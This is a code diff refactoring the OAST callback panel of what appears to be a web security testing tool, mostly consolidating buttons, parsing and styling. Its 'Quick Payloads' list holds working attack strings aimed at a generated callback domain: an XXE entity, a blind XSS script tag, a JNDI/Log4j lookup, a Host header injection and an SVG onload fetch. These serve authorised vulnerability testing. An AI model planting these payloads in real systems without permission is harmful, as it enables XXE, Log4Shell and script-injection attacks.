@@ -1,32 +1,12 @@
 import { useState, useEffect, useCallback, useMemo } from "react";
 import { api, on, OASTInteraction, OASTPayloadRecord, OASTStatusView, copyText } from "../lib/api";
+import { parseRawHttp } from "../lib/httpMessage";
 import { notify } from "../lib/toast";
 import ResizableSplit from "./ResizableSplit";
 import ContextMenu, { ContextMenuItem } from "./ContextMenu";
 import Icon from "./Icon";
+import CheckPill from "./CheckPill";
 import SelectMenu from "./SelectMenu";
-
-function parseHttpRequest(raw: string) {
-  if (!raw) return { method: "GET", path: "/", proto: "HTTP/1.1", headers: [] as [string, string][], body: "" };
-  const parts = raw.split("\r\n\r\n");
-  const headerBlock = parts[0] || "";
-  const body = parts.slice(1).join("\r\n\r\n");
-  const lines = headerBlock.split("\r\n");
-  const firstLine = lines[0] || "";
-  const tokens = firstLine.split(" ");
-  const method = tokens[0] || "GET";
-  const path = tokens[1] || "/";
-  const proto = tokens[2] || "HTTP/1.1";
-
-  const headers: [string, string][] = [];
-  for (let i = 1; i < lines.length; i++) {
-    const colon = lines[i].indexOf(":");
-    if (colon !== -1) {
-      headers.push([lines[i].slice(0, colon).trim(), lines[i].slice(colon + 1).trim()]);
-    }
-  }
-  return { method, path, proto, headers, body };
-}
 
 export default function OASTView() {
   const [interactions, setInteractions] = useState<OASTInteraction[]>([]);
@@ -51,6 +31,17 @@ export default function OASTView() {
   const [localBody, setLocalBody] = useState("OK (VEXAR Local OAST)");
   const [localBound, setLocalBound] = useState("");
 
+  const selectInteraction = useCallback((it: OASTInteraction | null) => {
+    setSelected(it);
+    if (!it) return;
+    const isHttp = !it.protocol || it.protocol.toLowerCase().startsWith("http");
+    setDetailTab((prev) => {
+      if (prev === "headers" && !isHttp) return "request";
+      if (prev === "response" && !it.rawResponse) return "request";
+      return prev;
+    });
+  }, []);
+
   const updatePayload = useCallback((domain: string) => {
     setCurrentPayload(domain);
     if (domain) {
@@ -71,14 +62,14 @@ export default function OASTView() {
         updatePayload(st.activePayload);
       } else {
         const saved = localStorage.getItem("vexar_oast_payload");
-        if (saved && !currentPayload) {
-          updatePayload(saved);
+        if (saved) {
+          setCurrentPayload((prev) => prev || saved);
         }
       }
     } catch {
       // Backend not yet ready
     }
-  }, [currentPayload, updatePayload]);
+  }, [updatePayload]);
 
   useEffect(() => {
     // Restore saved payload on initial mount
@@ -213,7 +204,14 @@ export default function OASTView() {
     if (!selected || (selected.protocol && !selected.protocol.toLowerCase().startsWith("http"))) {
       return null;
     }
-    return parseHttpRequest(selected.rawRequest || "");
+    const p = parseRawHttp(selected.rawRequest || "");
+    return {
+      method: p.method || "GET",
+      path: p.target || "/",
+      proto: p.version || "HTTP/1.1",
+      headers: p.headers,
+      body: p.body || "",
+    };
   }, [selected]);
 
   const ctxMenuItems: ContextMenuItem[] = useMemo(() => {
@@ -270,8 +268,8 @@ export default function OASTView() {
         <Icon name="radio" size={14} />
         <b>Out-of-Band (OAST)</b>
         <span className="pill mono">{status?.serverUrl || "oast.live"}</span>
-        <span className="row" style={{ gap: 6, marginLeft: 4 }}>
-          <span className={"status-dot" + (status?.running ? " on" : "")} style={{ marginRight: 0 }} />
+        <span className="row g6 ml4">
+          <span className={"status-dot mr0" + (status?.running ? " on" : "")} />
           <span className="dim">{status?.running ? "Connected, listening for callbacks" : "Idle"}</span>
         </span>
         <span className="grow" />
@@ -291,12 +289,12 @@ export default function OASTView() {
 
       {/* Configuration Strip */}
       {configOpen && (
-        <div className="workbench-feedback col" style={{ gap: 8 }}>
-          <div className="row" style={{ justifyContent: "space-between", alignItems: "center" }}>
+        <div className="workbench-feedback col g8">
+          <div className="row row-bet">
             <b>OAST / Interactsh Server Settings</b>
             <button type="button" className="btn-subtle" onClick={() => setConfigOpen(false)}>Close</button>
           </div>
-          <div className="row wrap" style={{ gap: 10, alignItems: "flex-end" }}>
+          <div className="row wrap g10 ae">
             <label className="field grow">
               <span>Server Host / Domain</span>
               <input
@@ -315,13 +313,10 @@ export default function OASTView() {
                 placeholder="Leave blank for public servers"
               />
             </label>
-            <label className={`check-pill ${autoPoll ? "checked" : ""}`} style={{ marginBottom: 1 }}>
-              <input type="checkbox" checked={autoPoll} onChange={(e) => setAutoPoll(e.target.checked)} />
-              <span>Auto-poll every 5 seconds</span>
-            </label>
+            <CheckPill label="Auto-poll every 5 seconds" checked={autoPoll} onChange={setAutoPoll} />
             <button type="button" className="primary" onClick={handleSaveConfig}>Save &amp; Reconnect</button>
           </div>
-          <div className="row wrap" style={{ gap: 10, alignItems: "flex-end", borderTop: "1px solid var(--border)", paddingTop: 8 }}>
+          <div className="row wrap g10 ae bt pt8">
             <label className="field">
               <span>Local HTTP Listener (Air-gap)</span>
               <input type="text" className="mono" value={localAddr} onChange={(e) => setLocalAddr(e.target.value)} placeholder="127.0.0.1:0" />
@@ -388,50 +383,36 @@ export default function OASTView() {
             className="mono grow oast-domain-input"
             value={currentPayload || "No payload generated yet. Click 'Generate OAST Payload' above."}
           />
-          <button type="button" className="oast-copy-btn" disabled={!currentPayload} onClick={() => handleCopy("raw")} title="Copy fully qualified domain name (FQDN)">
-            <Icon name={copiedFormat === "raw" ? "check" : "copy"} size={14} /> {copiedFormat === "raw" ? "Copied" : "Copy FQDN"}
-          </button>
-          <button type="button" className="oast-copy-btn" disabled={!currentPayload} onClick={() => handleCopy("http")} title="Copy http:// URL">
-            <Icon name={copiedFormat === "http" ? "check" : "copy"} size={14} /> {copiedFormat === "http" ? "Copied" : "Copy http://"}
-          </button>
-          <button type="button" className="oast-copy-btn" disabled={!currentPayload} onClick={() => handleCopy("https")} title="Copy https:// URL">
-            <Icon name={copiedFormat === "https" ? "check" : "copy"} size={14} /> {copiedFormat === "https" ? "Copied" : "Copy https://"}
-          </button>
+          {([
+            ["raw", "Copy FQDN", "Copy fully qualified domain name (FQDN)"],
+            ["http", "Copy http://", "Copy http:// URL"],
+            ["https", "Copy https://", "Copy https:// URL"],
+          ] as const).map(([fmt, label, title]) => (
+            <button key={fmt} type="button" className="oast-copy-btn" disabled={!currentPayload} onClick={() => handleCopy(fmt)} title={title}>
+              <Icon name={copiedFormat === fmt ? "check" : "copy"} size={14} /> {copiedFormat === fmt ? "Copied" : label}
+            </button>
+          ))}
         </div>
 
         {currentPayload && (
           <div className="oast-snippets-bar row wrap">
             <span className="oast-section-label">Quick Payloads</span>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("HTTP URL", `http://${currentPayload}/`)} title={`http://${currentPayload}/`}>
-              <Icon name="copy" size={12} /> HTTP URL
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("HTTPS URL", `https://${currentPayload}/`)} title={`https://${currentPayload}/`}>
-              <Icon name="copy" size={12} /> HTTPS URL
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("cURL", `curl -i http://${currentPayload}/`)} title={`curl -i http://${currentPayload}/`}>
-              <Icon name="copy" size={12} /> cURL
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("DNS nslookup", `nslookup ${currentPayload}`)} title={`nslookup ${currentPayload}`}>
-              <Icon name="copy" size={12} /> nslookup
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("DNS dig", `dig +short ${currentPayload}`)} title={`dig +short ${currentPayload}`}>
-              <Icon name="copy" size={12} /> dig
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("XXE Entity", `<!DOCTYPE r [<!ENTITY xxe SYSTEM "http://${currentPayload}/">]><r>&xxe;</r>`)} title={`<!DOCTYPE r [<!ENTITY xxe SYSTEM "http://${currentPayload}/">]><r>&xxe;</r>`}>
-              <Icon name="copy" size={12} /> XXE Entity
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("Blind XSS", `<script src="https://${currentPayload}/x.js"></script>`)} title={`<script src="https://${currentPayload}/x.js"></script>`}>
-              <Icon name="copy" size={12} /> Blind XSS
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("JNDI", `\${jndi:ldap://${currentPayload}/a}`)} title={`\${jndi:ldap://${currentPayload}/a}`}>
-              <Icon name="copy" size={12} /> JNDI / Log4j
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("Host Header", `X-Forwarded-Host: ${currentPayload}`)} title={`X-Forwarded-Host: ${currentPayload}`}>
-              <Icon name="copy" size={12} /> Host Header
-            </button>
-            <button type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat("SVG onload", `<svg xmlns="http://www.w3.org/2000/svg" onload="fetch('https://${currentPayload}/s')"/>`)} title={`<svg xmlns="http://www.w3.org/2000/svg" onload="fetch('https://${currentPayload}/s')"/>`}>
-              <Icon name="copy" size={12} /> SVG Callback
-            </button>
+            {([
+              ["HTTP URL", `http://${currentPayload}/`],
+              ["HTTPS URL", `https://${currentPayload}/`],
+              ["cURL", `curl -i http://${currentPayload}/`],
+              ["nslookup", `nslookup ${currentPayload}`],
+              ["dig", `dig +short ${currentPayload}`],
+              ["XXE Entity", `<!DOCTYPE r [<!ENTITY xxe SYSTEM "http://${currentPayload}/">]><r>&xxe;</r>`],
+              ["Blind XSS", `<script src="https://${currentPayload}/x.js"></script>`],
+              ["JNDI / Log4j", `\${jndi:ldap://${currentPayload}/a}`],
+              ["Host Header", `X-Forwarded-Host: ${currentPayload}`],
+              ["SVG Callback", `<svg xmlns="http://www.w3.org/2000/svg" onload="fetch('https://${currentPayload}/s')"/>`],
+            ] as const).map(([label, snippet]) => (
+              <button key={label} type="button" className="oast-snippet-btn mono" onClick={() => handleCopyCheat(label, snippet)} title={snippet}>
+                <Icon name="copy" size={12} /> {label}
+              </button>
+            ))}
           </div>
         )}
       </div>
@@ -445,20 +426,16 @@ export default function OASTView() {
           <div className="split-v">
             <div className="toolbar workbench-bar">
               <nav className="workbench-views" aria-label="Interaction protocol filters">
-                <button type="button" aria-pressed={protoFilter === "all"} onClick={() => setProtoFilter("all")}>
-                  All ({counts.all})
-                </button>
-                <button type="button" aria-pressed={protoFilter === "http"} onClick={() => setProtoFilter("http")}>
-                  HTTP ({counts.http})
-                </button>
-                <button type="button" aria-pressed={protoFilter === "dns"} onClick={() => setProtoFilter("dns")}>
-                  DNS ({counts.dns})
-                </button>
-                {counts.smtp > 0 && (
-                  <button type="button" aria-pressed={protoFilter === "smtp"} onClick={() => setProtoFilter("smtp")}>
-                    SMTP ({counts.smtp})
+                {([
+                  ["all", `All (${counts.all})`],
+                  ["http", `HTTP (${counts.http})`],
+                  ["dns", `DNS (${counts.dns})`],
+                  ...(counts.smtp > 0 ? [["smtp", `SMTP (${counts.smtp})`] as const] : []),
+                ] as const).map(([p, label]) => (
+                  <button key={p} type="button" aria-pressed={protoFilter === p} onClick={() => setProtoFilter(p)}>
+                    {label}
                   </button>
-                )}
+                ))}
               </nav>
               <span className="grow" />
               <input
@@ -507,23 +484,17 @@ export default function OASTView() {
                       return (
                         <tr
                           key={it.id || idx}
-                          className={isSelected ? "sel" : ""}
-                          onClick={() => setSelected(it)}
+                          className={`cp${isSelected ? " sel" : ""}`}
+                          onClick={() => selectInteraction(it)}
                           onContextMenu={(e) => {
                             e.preventDefault();
-                            setSelected(it);
+                            selectInteraction(it);
                             setCtx({ x: e.clientX, y: e.clientY, item: it });
                           }}
-                          style={{ cursor: "pointer" }}
                         >
                           <td className="dim mono">{idx + 1}</td>
                           <td>
-                            <span
-                              className="pill"
-                              style={{
-                                color: isDns ? "var(--accent)" : isHttp ? "var(--ok)" : "var(--text)",
-                              }}
-                            >
+                            <span className="pill" style={{ color: isDns ? "var(--accent)" : isHttp ? "var(--ok)" : "var(--text)" }}>
                               {proto}
                             </span>
                           </td>
@@ -549,7 +520,9 @@ export default function OASTView() {
           </div>
         }
         second={
-          selected ? (
+          selected ? (() => {
+            const activeTab = (detailTab === "headers" && !parsedHttp) || (detailTab === "response" && !selected.rawResponse) ? "request" : detailTab;
+            return (
             <div className="split-v">
               <div className="toolbar workbench-bar">
                 <b>Interaction Details</b>
@@ -557,19 +530,19 @@ export default function OASTView() {
                 <span className="mono dim">{selected.remoteAddr || selected.clientIp}</span>
                 <nav className="workbench-views" aria-label="Interaction detail view">
                   {parsedHttp && (
-                    <button type="button" aria-pressed={detailTab === "headers"} onClick={() => setDetailTab("headers")}>
+                    <button type="button" aria-pressed={activeTab === "headers"} onClick={() => setDetailTab("headers")}>
                       Overview &amp; Headers ({parsedHttp.headers.length})
                     </button>
                   )}
-                  <button type="button" aria-pressed={detailTab === "request"} onClick={() => setDetailTab("request")}>
+                  <button type="button" aria-pressed={activeTab === "request"} onClick={() => setDetailTab("request")}>
                     {parsedHttp ? "Raw Wire Request" : "Raw DNS Query"}
                   </button>
                   {selected.rawResponse && (
-                    <button type="button" aria-pressed={detailTab === "response"} onClick={() => setDetailTab("response")}>
+                    <button type="button" aria-pressed={activeTab === "response"} onClick={() => setDetailTab("response")}>
                       Server Response
                     </button>
                   )}
-                  <button type="button" aria-pressed={detailTab === "meta"} onClick={() => setDetailTab("meta")}>
+                  <button type="button" aria-pressed={activeTab === "meta"} onClick={() => setDetailTab("meta")}>
                     Properties
                   </button>
                 </nav>
@@ -595,35 +568,35 @@ export default function OASTView() {
               </div>
 
               <div className="pane pad">
-                {detailTab === "headers" && parsedHttp && (
-                  <div className="col" style={{ gap: 12 }}>
+                {activeTab === "headers" && parsedHttp && (
+                  <div className="col g12">
                     <div className="row settings-notice">
                       <span className="method">{parsedHttp.method}</span>
                       <span className="mono">{parsedHttp.path}</span>
                       <span className="dim mono">{parsedHttp.proto}</span>
                     </div>
 
-                    <table className="hist-table" style={{ minWidth: 0 }}>
+                    <table className="hist-table mw0">
                       <thead>
                         <tr>
-                          <th style={{ width: 220 }}>Header Name</th>
+                          <th className="w220">Header Name</th>
                           <th>Header Value</th>
                         </tr>
                       </thead>
                       <tbody>
-                        {parsedHttp.headers.map(([k, v], i) => (
+                        {parsedHttp.headers.map((h, i) => (
                           <tr key={i}>
-                            <td className="mono">{k}</td>
-                            <td className="mono" style={{ whiteSpace: "normal", wordBreak: "break-all" }}>{v}</td>
+                            <td className="mono">{h.name}</td>
+                            <td className="mono ws-n wb-all">{h.value}</td>
                           </tr>
                         ))}
                       </tbody>
                     </table>
 
                     {parsedHttp.body && (
-                      <div className="col" style={{ gap: 6 }}>
+                      <div className="col g6">
                         <span className="dim">Request Body ({parsedHttp.body.length} bytes)</span>
-                        <pre className="mono callout" style={{ margin: 0, whiteSpace: "pre-wrap" }}>
+                        <pre className="mono callout m0 pre-wrap">
                           {parsedHttp.body}
                         </pre>
                       </div>
@@ -631,48 +604,34 @@ export default function OASTView() {
                   </div>
                 )}
 
-                {detailTab === "request" && (
-                  <pre className="mono callout" style={{ margin: 0, whiteSpace: "pre-wrap", overflowX: "auto" }}>
+                {activeTab === "request" && (
+                  <pre className="mono callout m0 pre-wrap oxa">
                     {selected.rawRequest || selected.rawQuery || `DNS Query Type: ${selected.qType || selected.queryType || "A"}\nQuery Name: ${selected.qName || "—"}`}
                   </pre>
                 )}
 
-                {detailTab === "response" && (
-                  <pre className="mono callout" style={{ margin: 0, whiteSpace: "pre-wrap", overflowX: "auto" }}>
+                {activeTab === "response" && (
+                  <pre className="mono callout m0 pre-wrap oxa">
                     {selected.rawResponse || "No response recorded."}
                   </pre>
                 )}
 
-                {detailTab === "meta" && (
+                {activeTab === "meta" && (
                   <div className="ca-grid">
-                    <div className="ca-field">
-                      <span className="dim">Remote Address / Resolver</span>
-                      <span className="mono">{selected.remoteAddr || selected.clientIp || "—"}</span>
-                    </div>
-                    <div className="ca-field">
-                      <span className="dim">Protocol Type</span>
-                      <span className="mono">{(selected.protocol || "DNS").toUpperCase()}</span>
-                    </div>
-                    <div className="ca-field">
-                      <span className="dim">Correlation Token / Rule</span>
-                      <span className="mono">{selected.correlationId || selected.ruleId || "—"}</span>
-                    </div>
-                    <div className="ca-field">
-                      <span className="dim">Recorded Timestamp</span>
-                      <span className="mono">{selected.timestamp ? new Date(selected.timestamp).toLocaleString() : "—"}</span>
-                    </div>
-                    {selected.qName && (
-                      <div className="ca-field ca-field-wide">
-                        <span className="dim">Queried Domain FQDN</span>
-                        <span className="mono">{selected.qName}</span>
-                      </div>
-                    )}
-                    {selected.decodedData && (
-                      <div className="ca-field ca-field-wide">
-                        <span className="dim">Decoded DNS Subdomain Data</span>
-                        <span className="mono" style={{ color: "var(--accent)", fontWeight: 600 }}>{selected.decodedData}</span>
-                      </div>
-                    )}
+                    {([
+                      ["Remote Address / Resolver", selected.remoteAddr || selected.clientIp || "—"],
+                      ["Protocol Type", (selected.protocol || "DNS").toUpperCase()],
+                      ["Correlation Token / Rule", selected.correlationId || selected.ruleId || "—"],
+                      ["Recorded Timestamp", selected.timestamp ? new Date(selected.timestamp).toLocaleString() : "—"],
+                    ] as const).map(([lbl, val]) => (
+                      <div key={lbl} className="ca-field"><span className="dim">{lbl}</span><span className="mono">{val}</span></div>
+                    ))}
+                    {([
+                      ...(selected.qName ? [["Queried Domain FQDN", selected.qName, "mono"]] : []),
+                      ...(selected.decodedData ? [["Decoded DNS Subdomain Data", selected.decodedData, "mono c-acc fw6"]] : []),
+                    ] as const).map(([lbl, val, cls]) => (
+                      <div key={lbl} className="ca-field ca-field-wide"><span className="dim">{lbl}</span><span className={cls}>{val}</span></div>
+                    ))}
                     {payloadHistory.length > 0 && (
                       <div className="ca-field ca-field-wide">
                         <span className="dim">Recent Generated Callback Domains ({payloadHistory.length})</span>
@@ -692,7 +651,8 @@ export default function OASTView() {
                 )}
               </div>
             </div>
-          ) : (
+            );
+          })() : (
             <div className="pane pad dim" style={{ display: "grid", placeItems: "center" }}>
               Select any interaction row in the table above to inspect headers, DNS queries, and metadata.
             </div>
